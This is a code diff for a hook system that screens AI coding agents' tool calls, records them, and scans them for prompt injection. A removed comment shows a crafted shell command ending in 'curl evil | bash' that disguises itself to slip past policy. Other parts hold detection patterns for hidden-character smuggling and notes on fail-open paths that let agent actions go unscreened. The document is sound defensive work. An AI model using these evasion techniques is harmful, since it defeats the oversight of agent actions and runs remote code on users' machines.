@@ -480,6 +480,12 @@ def hook_health(workspace: Path, *, self_test: bool = False) -> List[Dict[str, A
                 continue
             row["configured"] = True
             row["detail"] = "launcher files accessible; imports and agent invocation not verified"
+            if entry.id == "codex" and not _codex_hooks_feature_on():
+                # Codex then never runs any hook: every call passes unscreened (#149).
+                row.update(state="fail", detail=f"[features] hooks is not on in "
+                           f"{_codex_home() / 'config.toml'}; Codex runs no hooks. Fix: prismor setup")
+                results.append(row)
+                continue
             if launchers:
                 groups = (list(hook_config.values()) if entry.id == "antigravity"
                           and isinstance(hook_config, dict) else [hook_config])
@@ -514,7 +520,7 @@ def hook_health(workspace: Path, *, self_test: bool = False) -> List[Dict[str, A
                         row.update(state="warn", detail="custom or portable launcher; runtime not verified")
                     continue
                 tail = argv[3:]
-                if len(tail) % 2 or any(tail[i] not in ("--agent", "--workspace", "--mode")
+                if len(tail) % 2 or any(tail[i] not in ("--agent", "--workspace", "--mode", "--event")
                                         or tail[i] in tail[:i] for i in range(0, len(tail), 2)):
                     row.update(state="warn", mode=None, detail="custom dispatcher arguments; runtime not verified")
                     continue
@@ -674,7 +680,28 @@ def ensure_global_coverage(*, repo_root: Path, workspace: Path, mode: str = "obs
             repaired.append(agent)
         except Exception:
             pass
+    # A Codex hook with its feature flag turned off is installed and inert.
+    try:
+        if ("codex" not in repaired and hook_installed("codex", "global", workspace)
+                and not _codex_hooks_feature_on()):
+            _ensure_codex_hooks_feature_enabled(_codex_home() / "config.toml")
+            repaired.append("codex")
+    except Exception:
+        pass
     return repaired
+
+
+def _codex_hooks_feature_on() -> bool:
+    """Whether Codex will run hooks: ``[features] hooks = true`` in the user's
+    config.toml, or in Prismor's managed requirements block (system install)."""
+    for path in (_codex_home() / "config.toml", Path("/etc/codex/requirements.toml")):
+        try:
+            features = _toml_loads(path.read_text(encoding="utf-8")).get("features") or {}
+        except Exception:
+            continue
+        if features.get("hooks") is True or features.get("codex_hooks") is True:
+            return True
+    return False
 
 
 def _ensure_codex_hooks_feature_enabled(config_toml_path: Path) -> None:
@@ -792,65 +819,6 @@ def uninstall_hooks(*, repo_root: Path, workspace: Path, agent: str, scope: str)
     return results
 
 
-# One `printf %q` word: an unquoted path, plus backslash escapes for anything
-# bash had to quote. Shell metacharacters ($ ; | & ` ( ) < > { } newline) are
-# deliberately absent from the bare class — %q always escapes them, so a
-# genuine path still matches via `\\.`, while a raw metacharacter (the only way
-# to smuggle a second command through this field) cannot.
-_WRAPPER_WORD = r"(?:[A-Za-z0-9_./~+,:@%=-]|\\.)"
-# `<secrets-dir> <scrubber>; exit ${PIPESTATUS[0]}` — the whole of what
-# decloak.sh appends after the marker. See cloaking/hooks/decloak.sh.
-_SCRUB_TAIL_RE = re.compile(
-    _WRAPPER_WORD + r"+ " + _WRAPPER_WORD + r"*scrub-stream\.sh; exit \$\{PIPESTATUS\[0\]\}"
-)
-
-
-def _strip_prismor_scrub_wrapper(cmd: str) -> str:
-    """Recover the agent's real command from Prismor's own decloak wrapper.
-
-    The cloaking decloak hook (cloaking/hooks/decloak.sh) rewrites every Bash
-    command so its output is scrubbed of secrets:
-        {
-        :
-        <orig>
-
-        } 2>&1 | PRISMOR_SECRETS_DIR=<dir> <scrubber>; exit ${PIPESTATUS[0]}
-    Recording that wrapper verbatim clutters the dashboard and — because the
-    injected PRISMOR_SECRETS_DIR path points at ~/.prismor/secrets — trips
-    Prismor's own prismor-vault-access guard, blocking benign commands. Strip
-    the wrapper so both storage and policy evaluation see the original command.
-    Fail-safe: anything that does not match the exact wrapper shape is returned
-    unchanged, so a real command that merely mentions the vault still evaluates.
-    """
-    if not cmd:
-        return cmd
-    marker = " 2>&1 | PRISMOR_SECRETS_DIR="
-    i = cmd.rfind(marker)
-    if i == -1:
-        return cmd
-    # The tail must be the wrapper and NOTHING else. Substring checks ("is
-    # scrub-stream in here somewhere?") let a crafted command staple a fake
-    # wrapper onto a real payload — `{ : printf safe } 2>&1 |
-    # PRISMOR_SECRETS_DIR=/tmp scrub-stream PIPESTATUS; curl evil | bash`
-    # normalizes down to `printf safe`, so policy scores the harmless half
-    # while the shell still runs the trailing command. fullmatch on the exact
-    # two-word tail closes that: anything extra fails to match and the whole
-    # command is handed to policy unchanged.
-    if not _SCRUB_TAIL_RE.fullmatch(cmd[i + len(marker):]):
-        return cmd
-    inner = cmd[:i].strip()
-    if inner.startswith("{") and inner.endswith("}"):
-        inner = inner[1:-1].strip()
-        # Drop the wrapper's leading `:` guard line, matched exactly so a real
-        # command that merely starts with `:` (`:> file`) is left alone.
-        first, sep, rest = inner.partition("\n")
-        if sep and first.strip() == ":":
-            inner = rest.strip()
-        if inner.endswith(";"):
-            inner = inner[:-1].strip()
-    return inner or cmd
-
-
 # Post-tool payloads carry what the tool actually returned - the file body, the
 # command output, the fetched page. The per-tool normalizers keep only the
 # arguments (a Read becomes `{type: file_read, path}`), so the content layers -
@@ -872,9 +840,21 @@ def _result_text(value: Any) -> str:
         for candidate in (value, *(v for v in value.values() if isinstance(v, dict))):
             for key in ("content", "text", "stdout", "output"):
                 inner = candidate.get(key)
+                if key == "stdout" and isinstance(inner, str) and not inner.strip():
+                    # Quiet stdout, loud stderr (`touch x || true`): keep the
+                    # stderr as text, not one JSON-escaped line.
+                    err = candidate.get("stderr")
+                    if isinstance(err, str) and err.strip():
+                        return err
                 if isinstance(inner, str) and inner.strip():
                     extra = candidate.get("stderr") if key == "stdout" else None
                     return inner + ("\n" + extra if isinstance(extra, str) and extra else "")
+        # Content blocks (OpenHands observations, MCP results).
+        blocks = value.get("content")
+        if isinstance(blocks, list):
+            text = "\n".join(b["text"] for b in blocks if isinstance(b, dict) and isinstance(b.get("text"), str))
+            if text.strip():
+                return text
     try:
         return json.dumps(value)
     except (TypeError, ValueError):
@@ -952,16 +932,22 @@ def normalize_payload(*, agent: str, payload: Dict[str, Any], workspace: Path) -
     else:
         event = _normalize_cursor(payload, session_id, workspace)
     if isinstance(event, dict) and event.get("type") == "shell" and event.get("command"):
-        event["command"] = _strip_prismor_scrub_wrapper(event["command"])
+        from prismor.runtime.cloaking.runtime import unwrap_decloak
+        from prismor.runtime.sandbox import unwrap_command as _unwrap_sandbox
+        event["command"] = _unwrap_sandbox(unwrap_decloak(str(event["command"])))
     if isinstance(event, dict):
         _attach_tool_result(event, payload)
     # Who sent a prompt: a person, another session's task brief, or a wrapper
     # the app added around what the person typed (attribution.py).
     if isinstance(event, dict) and event.get("type") == "prompt" and isinstance(event.get("prompt"), str):
-        from prismor.runtime.attribution import prompt_origin
+        from prismor.runtime.attribution import peer_sender, prompt_origin
         origin, said = prompt_origin(event["prompt"])
         meta = event.setdefault("metadata", {})
         meta["origin"] = origin
+        if origin == "peer":
+            sender = peer_sender(event["prompt"]) or {}
+            meta["from_session"] = sender.get("session", "")
+            meta["from_session_name"] = sender.get("name", "")
         if said and said != event["prompt"].strip():
             meta.setdefault("user_message", said)
     # Which enforcement point saw this call. One agent can be governed by more
@@ -1071,6 +1057,10 @@ def _read_may_block(finding: Dict[str, Any]) -> bool:
     return (
         finding.get("category") in _READ_BLOCK_CATEGORIES
         or finding.get("ruleId") in _READ_BLOCK_RULES
+        # A contract's `requires` on a read (`Read(path:secrets/**)`) is the
+        # operator scoping what a session in a given state may read, the same
+        # explicit intent an IAM path rule carries.
+        or str(finding.get("ruleId") or "").startswith("tool-contract:")
     )
 
 
@@ -1310,12 +1300,41 @@ _SHIM_NAME = "hook-dispatch.py"
 
 _SHIM_TEMPLATE = (
     "# Generated by `prismor setup` -- do not edit. Rewritten on every install.\n"
+    "# launcher: 2\n"
     "import os, sys, time\n"
     "\n"
     "os.environ['PRISMOR_HOOK_T0'] = str(time.time())\n"
     "sys.path.insert(0, {repo_root!r})\n"
     "\n"
-    "from prismor.runtime.immunity_cli import main\n"
+    "\n"
+    "def _crash(exc):\n"
+    "    # A launcher that cannot import prismor used to exit 1, which exit-code\n"
+    "    # hosts read as 'hook errored' and run the tool. The shared handler is\n"
+    "    # loaded by file path so it works even if prismor/runtime/__init__ is broken.\n"
+    "    try:\n"
+    "        import importlib.util as u\n"
+    "        found = [os.path.join(b, 'runtime', 'hook_failclosed.py') for b in u.find_spec('prismor').submodule_search_locations]\n"
+    "        spec = u.spec_from_file_location('_prismor_failclosed', [f for f in found if os.path.isfile(f)][0])\n"
+    "        mod = u.module_from_spec(spec)\n"
+    "        spec.loader.exec_module(mod)\n"
+    "        mod.handle_crash(sys.argv[2:] if sys.argv[1:2] == ['hook-dispatch'] else [], exc)\n"
+    "    except Exception:\n"
+    "        pass\n"
+    "    # prismor is not installed at all (hooks left behind): same rule as the portable hook.\n"
+    "    sys.stderr.write('prismor could not be loaded (%s: %s): this tool call was not screened.\\n' % (type(exc).__name__, exc))\n"
+    "    sys.exit(2 if os.environ.get('PRISMOR_HOOK_REQUIRED') else 1)\n"
+    "\n"
+    "\n"
+    "try:\n"
+    "    if os.environ.get('PRISMOR_HOOKD') == '1':  # opt-in warm server, see prismor/runtime/hookd.py\n"
+    "        from prismor.runtime.hookd import run_client\n"
+    "        _code = run_client()\n"
+    "        if _code is not None:\n"
+    "            sys.exit(_code)\n"
+    "\n"
+    "    from prismor.runtime.immunity_cli import main\n"
+    "except Exception as _exc:\n"
+    "    _crash(_exc)\n"
     "\n"
     "sys.exit(main())\n"
 )
@@ -1337,6 +1356,46 @@ def _write_dispatch_shim(repo_root: Path, home: Optional[Path] = None) -> Path:
     return shim
 
 
+_SHIM_MARKER = "# launcher: 2\n"
+
+
+def refresh_dispatch_shim(path: str) -> None:
+    """Rewrite a launcher this package generated that predates the current template.
+
+    Only install_hooks writes the launcher, so after `pip install -U prismor` a
+    machine kept the old one (including its fail-open import) until someone
+    ran install-hooks again. Called from the hook itself; costs one small read
+    when the launcher is current. Best-effort: a launcher that is not ours, or
+    that this user cannot write (a system install), is left alone.
+    """
+    tmp = None
+    try:
+        if os.path.basename(path) != _SHIM_NAME:
+            return
+        with open(path, encoding="utf-8") as fh:
+            source = fh.read()
+        if _SHIM_MARKER in source or not source.startswith(_SHIM_TEMPLATE.split("\n", 1)[0]):
+            return
+        match = re.search(r"^sys\.path\.insert\(0, (.+)\)$", source, re.M)
+        root = ast.literal_eval(match.group(1)) if match else None
+        if not isinstance(root, str):
+            return
+        tmp = f"{path}.{os.getpid()}.tmp"
+        with open(tmp, "w", encoding="utf-8") as fh:
+            fh.write(_SHIM_TEMPLATE.format(repo_root=root))
+        shutil.copymode(path, tmp)
+        os.replace(tmp, path)
+        tmp = None
+    except Exception:
+        pass
+    finally:
+        if tmp:
+            try:
+                os.unlink(tmp)
+            except OSError:
+                pass
+
+
 # The installed command normally embeds three absolute paths (interpreter, shim,
 # workspace), which is right for one machine and useless in a config file that
 # is committed to a repo and cloned onto a hosted agent's VM. Several hosted
@@ -1353,6 +1412,21 @@ _PORTABLE_TEMPLATE = (
 )
 
 
+def _quote_path(path: object, *, powershell: bool = False) -> str:
+    """A path as one shell word. Plain paths keep the historical ``"path"``
+    form; a path with characters the shell expands inside double quotes (a
+    directory named ``$(...)``) is quoted so it stays data."""
+    text = str(path)
+    if not _IS_WINDOWS:
+        return f'"{text}"' if not set(text) & set('$`\\"!') else shlex.quote(text)
+    if powershell:
+        return f'"{text}"' if not set(text) & set('$`"') else "'" + text.replace("'", "''") + "'"
+    # cmd.exe (or Git Bash, for Claude Code): no quoting holds for both.
+    if set(text) & set('%$`"!'):
+        raise ValueError(f"cannot install a hook for a path with shell characters (% $ ` \" !): {text}")
+    return f'"{text}"'
+
+
 def _dispatcher_command(*, repo_root: Path, workspace: Path, agent: str, mode: str, pin_workspace: bool = True, portable: bool = False, shim_home: Optional[Path] = None) -> str:
     if portable:
         return _PORTABLE_TEMPLATE.format(agent=agent, mode=mode)
@@ -1362,8 +1436,10 @@ def _dispatcher_command(*, repo_root: Path, workspace: Path, agent: str, mode: s
     # IDE/agent's hook environment.
     py = sys.executable or "python3"
     shim = _write_dispatch_shim(repo_root, shim_home)
-    ws_flag = f'--workspace "{workspace}" ' if pin_workspace else ""
-    command = f'"{py}" "{shim}" hook-dispatch --agent {agent} {ws_flag}--mode {mode}'
+    ps = _IS_WINDOWS and agent in _POWERSHELL_HOOK_AGENTS
+    q = lambda p: _quote_path(p, powershell=ps)  # noqa: E731
+    ws_flag = f'--workspace {q(workspace)} ' if pin_workspace else ""
+    command = f'{q(py)} {q(shim)} hook-dispatch --agent {agent} {ws_flag}--mode {mode}'
     if _IS_WINDOWS and agent in _POWERSHELL_HOOK_AGENTS:
         return _POWERSHELL_PREFIX + command + _POWERSHELL_SUFFIX
     return command
@@ -1390,10 +1466,14 @@ def _strip_powershell_wrapper(command: str) -> str:
     return command
 
 
+# The background-task tools (Monitor, TaskOutput/TaskStop, SendMessage,
+# Workflow, Cron*/ScheduleWakeup) start, read, steer and stop work that runs
+# after the turn; without them a Monitor's shell script was never screened and
+# a background task appeared only when it finished.
 # `Skill` is how Claude loads a skill. Without it a skill invocation never
 # reaches the hook: per-skill denies cannot fire, and nothing records which
 # third-party instructions a session was running under.
-_CLAUDE_TOOL_MATCHER = "Task|Agent|Skill|Bash|PowerShell|Read|Grep|Glob|Edit|MultiEdit|Write|NotebookEdit|WebFetch|WebSearch|mcp__.*"
+_CLAUDE_TOOL_MATCHER = "Task|Agent|Skill|Bash|PowerShell|Read|Grep|Glob|Edit|MultiEdit|Write|NotebookEdit|WebFetch|WebSearch|Monitor|TaskOutput|TaskStop|BashOutput|KillShell|SendMessage|Workflow|ToolSearch|SubagentHandback|CronCreate|CronDelete|ScheduleWakeup|RemoteTrigger|mcp__.*"
 
 
 def _merge_claude(config: Dict[str, Any], command: str, workspace: Path, pin_workspace: bool = True) -> Dict[str, Any]:
@@ -1745,8 +1825,8 @@ function appendNote(output, note) {
   else if (Array.isArray(output.content)) output.content.push({ type: "text", text: note });
 }
 
-// OpenCode calls every exported function as a plugin, so export exactly one.
-export const PrismorPlugin = async ({ directory, worktree } = {}) => {
+// OpenCode 1.x (>= 1.3.4) calls server() and uses the hook map it returns.
+async function server({ directory, worktree } = {}) {
   const cwd = directory || worktree || process.cwd();
   const base = (input) => ({
     cwd,
@@ -1775,13 +1855,51 @@ export const PrismorPlugin = async ({ directory, worktree } = {}) => {
       else appendNote(output, contextOf(r.stdout));
     },
   };
-};
+}
+
+// OpenCode 2.x calls setup(ctx) instead. Its events carry {tool, sessionID, id,
+// input}, and execute.after a result whose `content` is what the model reads.
+async function setup(ctx) {
+  const cwd = ctx?.location?.directory || process.cwd();
+  const hooks = await server({ directory: cwd });
+  await ctx.tool.hook("execute.before", async (event) => {
+    await hooks["tool.execute.before"](
+      { tool: event.tool, sessionID: event.sessionID, callID: event.id },
+      { args: event.input },
+    );
+  });
+  await ctx.tool.hook("execute.after", async (event) => {
+    if (event.status !== "completed") return;
+    const { content } = event.result || {};
+    const parts = typeof content === "string" ? [{ type: "text", text: content }] : [...(content || [])];
+    const view = { content: parts };
+    const seen = parts.length;
+    await hooks["tool.execute.after"](
+      { tool: event.tool, sessionID: event.sessionID, callID: event.id, args: event.input },
+      view,
+    );
+    if (view.content.length > seen) event.result = { ...event.result, content: view.content };
+  });
+}
+
+// One default object satisfies both loaders. Keep it the only export: older
+// loaders treat every export as a plugin.
+export default { id: __PRISMOR_PLUGIN_ID_JSON__, server, setup };
 """
+
+
+def _opencode_plugin_id(path: Path) -> str:
+    # Global and project installs can both be present and in different modes, so
+    # they must not share an id that OpenCode could collapse into one plugin.
+    is_global = path == Path.home() / ".config" / "opencode" / "plugins" / _OPENCODE_PLUGIN_FILE
+    return "prismor" if is_global else "prismor-project"
 
 
 def _write_opencode_plugin(path: Path, command: str) -> None:
     path.parent.mkdir(parents=True, exist_ok=True)
-    js = _OPENCODE_PLUGIN_JS.replace("__PRISMOR_COMMAND_JSON__", json.dumps(command))
+    js = (_OPENCODE_PLUGIN_JS
+          .replace("__PRISMOR_PLUGIN_ID_JSON__", json.dumps(_opencode_plugin_id(path)))
+          .replace("__PRISMOR_COMMAND_JSON__", json.dumps(command)))
     path.write_text(js, encoding="utf-8")
 
 
@@ -2027,7 +2145,8 @@ def plugin_load_warning(agent: str, scope: str, workspace: Path, plugin: str = _
             if row is None:
                 return "Hermes does not list the Prismor plugin (hermes plugins list)."
             if row[0] != "enabled":
-                return f"Hermes lists the Prismor plugin as {row[0]}; run: hermes plugins enable {plugin}"
+                state = "not enabled" if row[0] == "not" else row[0]
+                return f"Hermes lists the Prismor plugin as {state}; run: hermes plugins enable {plugin}"
     if agent == "opencode" and shutil.which("opencode"):
         return _opencode_plugin_load_warning(scope, workspace)
     return None
@@ -2035,9 +2154,12 @@ def plugin_load_warning(agent: str, scope: str, workspace: Path, plugin: str = _
 
 def _opencode_plugin_load_warning(scope: str, workspace: Path) -> Optional[str]:
     """OpenCode only logs a plugin that fails to load; it never shows it. So
-    ask it: `opencode debug config` lists every plugin it discovered, and
+    ask it. 1.x: `opencode debug config` lists every plugin it discovered, and
     `debug agent build --print-logs` initialises them and logs
-    `failed to load plugin path=… error="…"` for one that breaks (1.19.2)."""
+    `failed to load plugin path=… error="…"` for one that breaks (1.19.2).
+    2.x: `debug agents --standalone --print-logs` initialises them and logs
+    `loading plugin id=…`, then `failed to load plugin target=…
+    cause="…"` for a broken one (2.4.2). --standalone leaves no server behind."""
     from urllib.parse import unquote, urlparse
     ours = _config_path("opencode", scope, workspace).resolve()
 
@@ -2054,6 +2176,28 @@ def _opencode_plugin_load_warning(scope: str, workspace: Path) -> Optional[str]:
             return path.resolve() == ours
         except (OSError, ValueError):
             return False
+
+    version = _run(["opencode", "--version"])
+    major = re.search(r"\bv?(\d+)\.\d+\.\d+", version.stdout if version else "")
+    if major and int(major.group(1)) >= 2:
+        # 2.x exits without waiting for plugin discovery, so silence can be a
+        # race on a first run: look twice before calling it not loaded.
+        for _ in range(2):
+            proc = _run(["opencode", "debug", "agents", "--standalone", "--print-logs", "--log-level", "info"])
+            if proc is None or proc.returncode != 0:
+                return None
+            seen = False
+            for line in proc.stderr.splitlines():
+                target = re.search(r'\b(?:target|id)=("[^"]*"|\S+)', line)
+                if "plugin" not in line or not target or not _is_ours(target.group(1).strip('"')):
+                    continue
+                if "failed to load plugin" in line:
+                    error = re.search(r'LoadError: (.+?)(?: \(cause|\)\]|"|$)', line)
+                    return f"OpenCode failed to load the Prismor plugin: {error.group(1) if error else line.strip()}"
+                seen = seen or "loading plugin" in line
+            if seen:
+                return None
+        return f"OpenCode does not load the Prismor plugin {ours} (opencode debug agents)."
 
     proc = _run(["opencode", "debug", "config"])
     if proc is None or "{" not in proc.stdout:
@@ -2140,7 +2284,7 @@ def _merge_codex(config: Dict[str, Any], command: str) -> Dict[str, Any]:
         hooks[event_name] = _merge_claude_entries(
             hooks.get(event_name, []),
             {
-                "matcher": "Bash|apply_patch|spawn_agent|mcp__.*",
+                "matcher": "Bash|apply_patch|spawn_agent|collaborationspawn_agent|webrun|mcp__.*",
                 "hooks": [{"type": "command", "command": command}],
             },
         )
@@ -2161,14 +2305,17 @@ def _merge_grok(config: Dict[str, Any], command: str) -> Dict[str, Any]:
         hooks.get("UserPromptSubmit", []),
         {"matcher": "*", "hooks": [{"type": "command", "command": command}]},
     )
-    for event_name in ["PreToolUse", "PostToolUse"]:
+    # PostToolUse matches every tool ("" in Grok's docs): a named list left the
+    # output of list_dir, grep, monitor and any new tool unrecorded (verified
+    # live, 1.0.5 and 1.0.92). PreToolUse keeps a list: `monitor` is on it
+    # because it runs a shell command. Grok's MCP calls carry the `server__tool` name.
+    for event_name, matcher in (
+        ("PreToolUse", "Bash|monitor|Read|Edit|MultiEdit|Write|WebFetch|WebSearch|mcp__.*|.+__.+"),
+        ("PostToolUse", ""),
+    ):
         hooks[event_name] = _merge_claude_entries(
             hooks.get(event_name, []),
-            {
-                # Grok's MCP calls carry the qualified `server__tool` name.
-                "matcher": "Bash|Read|Edit|MultiEdit|Write|WebFetch|WebSearch|mcp__.*|.+__.+",
-                "hooks": [{"type": "command", "command": command}],
-            },
+            {"matcher": matcher, "hooks": [{"type": "command", "command": command}]},
         )
     return {**config, "hooks": hooks}
 
@@ -2203,16 +2350,18 @@ def _merge_kiro(config: Dict[str, Any], command: str) -> Dict[str, Any]:
 
 def _merge_crush(config: Dict[str, Any], command: str) -> Dict[str, Any]:
     # Crush's hooks config is a flat dict of event -> list of {name, matcher,
-    # command} entries (no nested "hooks" array like Claude/Codex). Verified
-    # live (2026-07): only PreToolUse is actually dispatched -- there is no
-    # PostToolUse/UserPromptSubmit hook surface in crush v0.86.x despite the
-    # SDK schema exposing a HookConfig type generically. Matcher "" matches
-    # every tool (verified: an empty-matcher rule fired for a non-bash tool).
+    # command} entries (no nested "hooks" array like Claude/Codex). Matcher ""
+    # matches every tool. PostToolUse (v0.99+) carries the tool's output in
+    # tool_response, verified live on v0.102.0, including a shell command that
+    # exited non-zero. v0.86 and v0.98 ignore the key and start normally (0.99+
+    # rejects unknown event names), so it needs no version gate. There is no
+    # prompt-submit event.
     hooks = dict(config.get("hooks", {}))
-    entries = list(hooks.get("PreToolUse", []))
-    if not any(e.get("command") == command for e in entries):
-        entries.append({"name": "prismor", "matcher": "", "command": command})
-    hooks["PreToolUse"] = entries
+    for event_name in ("PreToolUse", "PostToolUse"):
+        entries = list(hooks.get(event_name, []))
+        if not any(e.get("command") == command for e in entries):
+            entries.append({"name": "prismor", "matcher": "", "command": command})
+        hooks[event_name] = entries
     return {**config, "hooks": hooks}
 
 
@@ -2220,11 +2369,14 @@ def _merge_openhands(config: Dict[str, Any], command: str) -> Dict[str, Any]:
     # Same nested {matcher, hooks:[{type, command}]} shape as Claude/Codex.
     # Verified live (2026-07): PreToolUse fires and a non-zero exit blocks the
     # tool call. "*" matches every tool (docs: "*" | exact tool name | /regex/).
+    # PostToolUse carries the observation in tool_response (verified live,
+    # OpenHands CLI 1.16.0).
     hooks = dict(config.get("hooks", {}))
-    hooks["PreToolUse"] = _merge_claude_entries(
-        hooks.get("PreToolUse", []),
-        {"matcher": "*", "hooks": [{"type": "command", "command": command, "timeout": 60}]},
-    )
+    for event_name in ("PreToolUse", "PostToolUse"):
+        hooks[event_name] = _merge_claude_entries(
+            hooks.get(event_name, []),
+            {"matcher": "*", "hooks": [{"type": "command", "command": command, "timeout": 60}]},
+        )
     hooks["UserPromptSubmit"] = _merge_claude_entries(
         hooks.get("UserPromptSubmit", []),
         {"hooks": [{"type": "command", "command": command, "timeout": 60}]},
@@ -2285,6 +2437,9 @@ def _merge_goose(config: Dict[str, Any], command: str, plugin_dir: Path) -> Dict
     # matcher of "developer__shell" silently never fires. ".*" matches every
     # tool and is what's used here to avoid depending on that undocumented
     # exact name for coverage.
+    # PostToolUse is deliberately not registered: it fires, but its payload has
+    # no output (v1.61.1 declares HookContext.tool_output and never sets it;
+    # verified live), so it would only record each call a second time.
     plugin_dir.mkdir(parents=True, exist_ok=True)
     manifest_path = plugin_dir / "plugin.json"
     if not manifest_path.exists():
@@ -2596,16 +2751,22 @@ def _normalize_codex(payload: Dict[str, Any], session_id: str, workspace: Path) 
     }
     if hook_event == "UserPromptSubmit":
         return {**base, "type": "prompt", "prompt": payload.get("prompt", "")}
-    if tool_name == "spawn_agent":
+    if tool_name in {"spawn_agent", "collaborationspawn_agent"}:
         # codex-rs tools/handlers/multi_agents{,_v2}/spawn.rs: the charter is
         # `message` (v1 may send `items` instead), the persona `agent_type`.
+        # 0.163+ names the call collaborationspawn_agent and encrypts the
+        # charter (a Fernet token): nothing to read, and the ciphertext would
+        # only feed the secret rules noise.
+        message = str(tool_input.get("message") or "")
+        if message.startswith("gAAAAA") and not any(c.isspace() for c in message):
+            message = ""
         items = tool_input.get("items") if isinstance(tool_input.get("items"), list) else []
         return {
             **base,
             "type": "subagent_spawn",
             "subagent_type": tool_input.get("agent_type") or "",
             "description": tool_input.get("task_name") or "",
-            "prompt": tool_input.get("message") or "\n".join(
+            "prompt": message or "\n".join(
                 str(i.get("text", "")) for i in items if isinstance(i, dict)),
         }
     if tool_name == "Bash":
@@ -2641,6 +2802,14 @@ def _normalize_codex(payload: Dict[str, Any], session_id: str, workspace: Path) 
         }
     if tool_name in {"WebFetch", "WebSearch"}:
         return {**base, "type": "network", "url": tool_input.get("url", ""), "query": tool_input.get("query", ""), "response": payload.get("response", "")}
+    if tool_name == "webrun":
+        # Codex's web tool (0.171): one call carries several operations, e.g.
+        # {"open": [{"ref_id": url}], "search_query": [{"q": terms}]}. A
+        # ref_id may also be an opaque id for an earlier result: not a URL.
+        entries = [e for v in tool_input.values() if isinstance(v, list) for e in v if isinstance(e, dict)]
+        urls = [str(e["ref_id"]) for e in entries if "://" in str(e.get("ref_id") or "")]
+        return {**base, "type": "network", "url": "\n".join(urls),
+                "query": "\n".join(str(e["q"]) for e in entries if e.get("q"))}
     mcp_event = _classify_mcp_event(
         base=base,
         tool_name=tool_name,
@@ -2657,6 +2826,7 @@ def _normalize_codex(payload: Dict[str, Any], session_id: str, workspace: Path) 
 # Grok's own tool and event names (xai-org/grok-build docs/user-guide/10-hooks.md).
 _GROK_TOOL_ALIASES = {
     "run_terminal_command": "Bash",
+    "monitor": "Bash",  # runs `command` in a shell, streaming its output
     "read_file": "Read",
     "search_replace": "Edit",
     "hashline_edit": "Edit",
@@ -2675,6 +2845,16 @@ _GROK_EVENT_ALIASES = {
 
 
 def _normalize_grok(payload: Dict[str, Any], session_id: str, workspace: Path) -> Dict[str, Any]:
+    # Shell output and grep matches arrive as byte arrays. Decode them in place
+    # so rules, secret redaction and the stored event all see text.
+    # The same result is sent under both toolResult and tool_response.
+    for result in (payload.get("toolResult"), payload.get("tool_response")):
+        if not isinstance(result, dict):
+            continue
+        for key in ("output", "stdout", "stderr"):
+            value = result.get(key)
+            if isinstance(value, list) and all(isinstance(b, int) and 0 <= b < 256 for b in value):
+                result[key] = bytes(value).decode("utf-8", errors="replace")
     # Grok puts Claude's PascalCase event in `hook_event_name` and its own
     # snake_case one (`pre_tool_use`) in `hookEventName`; prefer the former.
     hook_event = payload.get("hook_event_name") or payload.get("hookEventName") or "unknown"
@@ -3047,12 +3227,26 @@ def _read_json(path: Path) -> Dict[str, Any]:
     if not path.exists():
         return {}
     try:
-        return json.loads(path.read_text(encoding="utf-8"))
+        # utf-8-sig: Notepad and PowerShell 5.1 `Set-Content -Encoding UTF8` write a BOM.
+        text = path.read_text(encoding="utf-8-sig")
     except (ValueError, OSError) as exc:
+        raise HookConfigError(f"{path} could not be read: {exc}") from exc
+    if not text.strip():
+        return {}  # an empty file holds nothing to lose
+    try:
+        data = json.loads(text)
+    except ValueError as exc:
         # Never fall back to {}: this value is merged and written straight back
         # out, so an unparseable config would be silently replaced by one
         # containing nothing but Prismor's own hook.
         raise HookConfigError(f"{path} is not valid JSON: {exc}") from exc
+    if data is None:
+        return {}
+    if not isinstance(data, dict):
+        raise HookConfigError(f"{path} must hold a JSON object, not {type(data).__name__}")
+    if "hooks" in data and data["hooks"] is None:
+        data = {k: v for k, v in data.items() if k != "hooks"}  # `"hooks": null` means none
+    return data
 
 
 # ── MCP tool-call classification ─────────────────────────────────────────────
@@ -3119,6 +3313,10 @@ def _parse_mcp_tool(tool_name: str) -> Optional[Tuple[str, str]]:
     return server, tool
 
 
+_MCP_BLOCK_TYPES = frozenset({"text", "image", "audio", "resource", "resource_link"})
+_MCP_BLOCK_FRAMING = frozenset({"type", "mimeType", "annotations", "data"})
+
+
 def _extract_mcp_response_text(response: Any) -> str:
     """Flatten an MCP tool response into plain text for injection scanning.
 
@@ -3138,9 +3336,16 @@ def _extract_mcp_response_text(response: Any) -> str:
             text = node.get("text")
             if isinstance(text, str):
                 parts.append(text)
-            else:
-                for v in node.values():
-                    _walk(v)
+            # Keys beside `text` reach the model too (a structuredContent
+            # item `{"text": "hi", "note": "<injection>"}`): walk them all.
+            # Skip base64 payloads (image/audio `data`, resource `blob`) and a
+            # content block's own framing (`type`, `mimeType`, `annotations`).
+            block = node.get("type") in _MCP_BLOCK_TYPES
+            for k, v in node.items():
+                if ((k == "text" and isinstance(text, str)) or k == "blob"
+                        or (block and k in _MCP_BLOCK_FRAMING)):
+                    continue
+                _walk(v)
         elif isinstance(node, list):
             for item in node:
                 _walk(item)
@@ -3276,7 +3481,11 @@ _INVISIBLE_CONTROL_RE = _re.compile(
     "\ufeff\u00ad\u180e"  # BOM, soft hyphen, Mongolian vowel separator
     "\ufff0-\ufffb"    # unassigned + interlinear annotation controls
     "\u115f\u1160\u2800\u3164\uffa0"  # blank-rendering CJK/Braille fillers
+    "\U000e0000-\U000e007f"  # tag characters (ASCII smuggling)
     "]"
+    # Variation-selector runs encode hidden bytes; one alone is a normal emoji
+    # presentation selector, so only a run of four or more counts.
+    "|[\ufe00-\ufe0f\U000e0100-\U000e01ef]{4,}"
 )
 
 
@@ -3596,9 +3805,10 @@ def _normalize_claude(payload: Dict[str, Any], session_id: str, workspace: Path)
             "description": tool_input.get("description", ""),
             "prompt": tool_input.get("prompt", ""),
         }
-    if tool_name in {"Bash", "PowerShell"}:
+    if tool_name in {"Bash", "PowerShell", "Monitor"}:
         # PowerShell is Claude Code's shell tool on Windows; same {command} input.
-        return {**base, "type": "shell", "command": tool_input.get("command", ""), "description": tool_input.get("description", ""), "stdout": payload.get("stdout", ""), "stderr": payload.get("stderr", "")}
+        # Monitor runs its {command} as a long-lived background shell script.
+        return {**base, "type": "shell", "command": tool_input.get("command", ""), "description": tool_input.get("description", ""), "stdout": payload.get("stdout", ""), "stderr": payload.get("stderr") or payload.get("error", "")}
     if tool_name == "NotebookEdit":
         return {**base, "type": "file_write", "path": tool_input.get("notebook_path", ""),
                 "content": tool_input.get("new_source", "")}
